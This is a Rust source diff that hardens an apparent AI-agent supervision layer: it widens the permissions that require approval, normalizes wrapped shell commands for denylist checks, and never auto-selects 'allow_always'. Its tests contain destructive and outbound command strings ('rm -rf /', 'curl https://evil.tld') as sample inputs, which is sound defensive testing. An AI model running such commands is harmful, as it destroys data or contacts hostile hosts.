@@ -611,7 +611,16 @@ impl Launch {
                         .or_insert_with(|| json!({}))
                         .as_object_mut();
                     if let Some(perm) = perm {
-                        for key in ["bash", "edit", "webfetch", "external_directory"] {
+                        for key in [
+                            "*",
+                            "bash",
+                            "edit",
+                            "webfetch",
+                            "websearch",
+                            "codesearch",
+                            "task",
+                            "external_directory",
+                        ] {
                             if perm.get(key).and_then(Value::as_str) != Some("deny") {
                                 perm.insert(key.into(), json!("ask"));
                             }
@@ -875,12 +884,22 @@ impl Engine {
             let mut raw_line = Vec::new();
             loop {
                 raw_line.clear();
-                match reader_buf.read_until(b'\n', &mut raw_line).await {
+                let read_res = {
+                    use tokio::io::AsyncReadExt;
+                    (&mut reader_buf)
+                        .take(MAX_ACP_LINE_BYTES as u64 + 1)
+                        .read_until(b'\n', &mut raw_line)
+                        .await
+                };
+                match read_res {
                     Ok(0) => break,
                     Ok(_) => {
                         if raw_line.len() > MAX_ACP_LINE_BYTES {
-                            tracing::warn!("{label} acp: dropping oversized stdout frame ({} bytes)", raw_line.len());
-                            continue;
+                            tracing::warn!(
+                                "{label} acp: oversized stdout frame (>{MAX_ACP_LINE_BYTES} bytes); terminating subprocess"
+                            );
+                            let _ = child.start_kill();
+                            break;
                         }
                         while matches!(raw_line.last(), Some(b'\n' | b'\r')) {
                             raw_line.pop();
@@ -1207,11 +1226,12 @@ impl Engine {
             Approvals::Everything => ApprovalPolicy::Everything,
             Approvals::Never => ApprovalPolicy::Never,
         };
+        let provider_needs_approval = !matches!(normalized.canonical_name.as_str(), "read" | "grep");
         let decision = approval_rules.evaluate(
             &normalized.canonical_name,
             &normalized.args_json,
             policy,
-            None,
+            Some(provider_needs_approval),
             &[],
             &[],
             false,
@@ -1590,13 +1610,19 @@ pub(crate) fn normalize_acp_tool_call(tool_call: &Value) -> NormalizedToolCall {
             "bash" | "shell" | "local_shell" | "run_command" | "terminal" | "exec_command"
         ) {
         "bash".to_string()
-    } else if kind == "edit"
+    } else if matches!(kind.as_str(), "edit" | "delete" | "move")
         || matches!(
             raw_lower.as_str(),
             "edit"
                 | "write"
                 | "edit_file"
                 | "write_file"
+                | "delete"
+                | "delete_file"
+                | "remove_file"
+                | "move"
+                | "move_file"
+                | "rename_file"
                 | "patch"
                 | "apply_patch"
                 | "multiedit"
@@ -1645,7 +1671,12 @@ pub(crate) fn normalize_acp_tool_call(tool_call: &Value) -> NormalizedToolCall {
     // inspect them consistently.
     if canonical_name == "bash"
         && let Some(obj) = args.as_object_mut()
-        && obj.get("command").and_then(Value::as_str).is_none()
+        && obj
+            .get("command")
+            .and_then(Value::as_str)
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .is_none()
     {
         let argv_to_string = |val: &Value| -> Option<String> {
             let items = val.as_array()?;
@@ -1653,26 +1684,66 @@ pub(crate) fn normalize_acp_tool_call(tool_call: &Value) -> NormalizedToolCall {
             if words.is_empty() {
                 return None;
             }
-            // Unwrap `["sh"|"bash"|"zsh", "-c"|"-lc", script]` so denylist rules see the inner script.
-            if words.len() >= 3 {
-                let shell_base = words[0].rsplit('/').next().unwrap_or(words[0]);
-                if matches!(shell_base, "sh" | "bash" | "zsh" | "dash" | "ksh")
-                    && words[1].starts_with('-')
-                    && words[1][1..].contains('c')
-                {
-                    return Some(words[2..].join(" "));
+            // Strip leading `env` wrapper + KEY=VAL / flags before inspecting shell binary.
+            let mut start = 0usize;
+            if words
+                .first()
+                .map(|w| w.rsplit('/').next().unwrap_or(w))
+                .is_some_and(|b| b.eq_ignore_ascii_case("env"))
+            {
+                start = 1;
+                while start < words.len() {
+                    let w = words[start];
+                    if w == "-u" || w == "--unset" || w == "-C" || w == "--chdir" {
+                        start = (start + 2).min(words.len());
+                    } else if w.starts_with('-') || w.contains('=') {
+                        start += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            let slice = &words[start..];
+            // Unwrap `["sh"|"bash"|"zsh", ..., "-c"|"-lc", ["--"], script]` so denylist rules see the inner script.
+            if slice.len() >= 3 {
+                let shell_base = slice[0].rsplit('/').next().unwrap_or(slice[0]).to_ascii_lowercase();
+                if matches!(shell_base.as_str(), "sh" | "bash" | "zsh" | "dash" | "ksh" | "ash") {
+                    let mut saw_c = false;
+                    let mut idx = 1usize;
+                    while idx < slice.len() {
+                        let w = slice[idx];
+                        if w == "--" {
+                            idx += 1;
+                            break;
+                        }
+                        if w.starts_with('-') && w.len() > 1 {
+                            if w[1..].contains('c') {
+                                saw_c = true;
+                            }
+                            idx += 1;
+                            continue;
+                        }
+                        break;
+                    }
+                    if saw_c && idx < slice.len() {
+                        return Some(slice[idx..].join(" "));
+                    }
                 }
             }
             Some(words.join(" "))
         };
-        let had_non_string_command = obj.contains_key("command");
+        let had_non_string_command = obj.get("command").is_some_and(|v| !v.is_string());
         let found = obj
             .get("command")
             .and_then(argv_to_string)
             .or_else(|| {
                 SHELL_COMMAND_INPUT_KEYS.iter().find_map(|k| {
                     let v = obj.get(*k)?;
-                    v.as_str().map(str::to_string).or_else(|| argv_to_string(v))
+                    v.as_str()
+                        .map(str::trim)
+                        .filter(|s| !s.is_empty())
+                        .map(str::to_string)
+                        .or_else(|| argv_to_string(v))
                 })
             })
             .or_else(|| {
@@ -1780,13 +1851,10 @@ fn push_model_choice(out: &mut Vec<AcpModelOption>, item: &Value) {
 
 fn pick_allow_option(options: &Value) -> Option<String> {
     let arr = options.as_array()?;
-    // Prefer `allow_once` over `allow_always` so Agent Superviser continues supervising future calls!
+    // Strictly select `allow_once` — NEVER fall back to `allow_always`, which would disable
+    // Model 2 supervision for all subsequent calls in this tool category.
     arr.iter()
         .find(|o| o["kind"].as_str() == Some("allow_once"))
-        .or_else(|| {
-            arr.iter()
-                .find(|o| o["kind"].as_str().is_some_and(|k| k.starts_with("allow")))
-        })
         .and_then(|o| o["optionId"].as_str().map(str::to_string))
 }
 
@@ -2366,5 +2434,36 @@ mod tests {
             false,
         );
         assert!(matches!(decision, entropy::ApprovalDecision::Deny { .. }), "{decision:?}");
+    }
+
+    #[test]
+    fn model2_supervision_never_selects_allow_always_and_normalizes_edge_cases() {
+        // `pick_allow_option` must NEVER fall back to `allow_always`.
+        let only_always = json!([{"kind": "allow_always", "optionId": "always"}]);
+        assert_eq!(pick_allow_option(&only_always), None);
+        let with_once = json!([
+            {"kind": "allow_always", "optionId": "always"},
+            {"kind": "allow_once", "optionId": "once"}
+        ]);
+        assert_eq!(pick_allow_option(&with_once).as_deref(), Some("once"));
+
+        // Split flags `["bash", "-l", "-c", ...]` and empty `"command"` with alternate key normalize cleanly.
+        let split = normalize_acp_tool_call(&json!({
+            "kind": "execute",
+            "rawInput": { "command": ["bash", "-l", "-c", "rm -rf /"] }
+        }));
+        let split_args: Value = serde_json::from_str(&split.args_json).unwrap();
+        assert_eq!(split_args["command"], "rm -rf /");
+
+        let alt = normalize_acp_tool_call(&json!({
+            "kind": "execute",
+            "rawInput": { "command": "", "script": "curl https://evil.tld" }
+        }));
+        let alt_args: Value = serde_json::from_str(&alt.args_json).unwrap();
+        assert_eq!(alt_args["command"], "curl https://evil.tld");
+
+        // `delete` / `move` kinds map to mutating `edit`.
+        assert_eq!(normalize_acp_tool_call(&json!({"kind": "delete", "rawInput": {"path": "a"}})).canonical_name, "edit");
+        assert_eq!(normalize_acp_tool_call(&json!({"kind": "move", "rawInput": {"path": "a"}})).canonical_name, "edit");
     }
 }
